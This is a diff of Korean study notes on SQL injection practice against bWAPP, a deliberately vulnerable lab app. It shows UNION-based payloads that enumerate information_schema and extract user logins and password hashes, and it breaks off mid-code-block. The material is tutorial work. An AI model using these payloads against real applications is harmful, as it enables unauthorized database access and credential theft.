@@ -4522,7 +4522,7 @@ SQL Injection할 때 싱글 쿼터(')를 자주 사용한다.
     # 비밀번호: bug
     ```
 2. use bWAPP > show tables
-    - **Q.** SELECT * FROM movie WHERE title='man' 제대로 실행되지 않는 이유?
+    - **Q.** SELECT * FROM movie WHERE title='man' 제대로 실행되지 않는 이유?<br>
       **A.** 검색을 할 때 LIKE를 사용해야 한다.
       ![1797906462203](image/application_security/1797906462203.png)
         
@@ -4547,33 +4547,40 @@ SQL Injection할 때 싱글 쿼터(')를 자주 사용한다.
         - 사용자 권한 확인: `user()`
         - 데이터베이스 확인: `database()`
 5. mysql database 정보 확인하기
-    ![1797916174620](image/application_security/1797916174620.png)<br>
+    - `show databases`를 통해 데이터베이스로 무엇이 있는지 확인한다.
     - mysql database를 쓰면 무조건 information_schema가 있다. mysql database에 대한 메타 데이터가 있다. mysql database가 가지고 있는 데이터베이스 이름, 테이블 이름, 컬럼 이름을 가지고 있다.
+    ![2026-12-26_113153](image/application_security/2026-12-26_113153.png)<br>
 
-    ![1797916536589](image/application_security/1797916536589.png)
     - information_schemas에 tables라는 테이블이 있다.
-    - tables 테이블의 TABLE_SCHEMA와 TABLE_NAME 컬럼이 존재한다.
+    ![2026-12-26_113532](image/application_security/2026-12-26_113532.png)
+    
+    - information_schema 데이터베이스에 tables 테이블이 존재한다.
+    - TABLES 테이블에 TABLE_SCHEMA와 TABLE_NAME 컬럼이 존재한다.
+    ![2026-12-26_114144](image/application_security/2026-12-26_114144.png)
 
-    ![1797916779359](image/application_security/1797916779359.png)
-    ```sql
-    SELECT * FROM movies WHERE title LIKE '%man' union select 1,table_schema,table_name,4,5,6,7 from information_schema.tables where table_schema='bWAPP'#%';
-    ```
-    - information_schema: 데이터베이스 이름
-    - tables: 테이블 이름
-    - 너무 많은 데이터가 조회되는 경우 where 절을 통해 필터링을 할 수 있다.
+    - information_schema 데이터베이스 안에 있는 tables라는 테이블에서 table_schema와 table_name이라는 열을 출력해달라는 쿼리를 입력한다.
+        - information_schema.tables의 의미: 데이터베이스_이름.테이블_이름
+        - 너무 많은 데이터가 조회되는 경우 where 절을 통해 필터링을 할 수 있다.
+        ```sql
+        SELECT * FROM movies WHERE title LIKE '%man' union select 1,table_schema,table_name,4,5,6,7 from information_schema.tables where table_schema='bWAPP'#%';
+        ```
+        ![2026-12-26_115818](image/application_security/2026-12-26_115818.png)
 6. users를 기준으로 해서 데이터 출력하기
     - 데이터베이스 이름: bWAPP
     - bWAPP 컬럼 이름: 
         - COLUMNS에 컬럼에 대한 정보가 들어있다.
     - SELECT * FROM COLUMNS WHERE TABLE_SCHEMA='bWAPP' AND TABLE_NAME='users';
-    - users db에 있는 컬럼 출력하기
-        ![1797918134132](image/application_security/1797918134132.png)
+    ![2026-12-26_134825](image/application_security/2026-12-26_134825.png)
+    - bWAPP 데이터베이스 users 테이블의 컬럼 이름 추출하기
+        ![2026-12-26_142451](image/application_security/2026-12-26_142451.png)
         ```
         man' UNION SELECT 1,TABLE_SCHEMA,TABLE_NAME,4,COLUMN_NAME,6,7 FROM information_schema.COLUMNS WHERE TABLE_SCHEMA='bWAPP' AND TABLE_NAME='users'#
         ```
-    - users db에 있는 정보 출력하기
+    - users 테이블에 있는 정보 출력하기
         ![1797918279254](image/application_security/1797918279254.png)
-        `man' UNION SELECT 1,login,password,email,admin,6,7 from bWAPP.users#`
+        ```
+        man' UNION SELECT 1,login,password,email,admin,6,7 from bWAPP.users#
+        ```
         - 어떤 해시 알고리즘을 사용하는지 알려주는 도구
             ```sql
             ┌──(kali㉿kali)-[~]
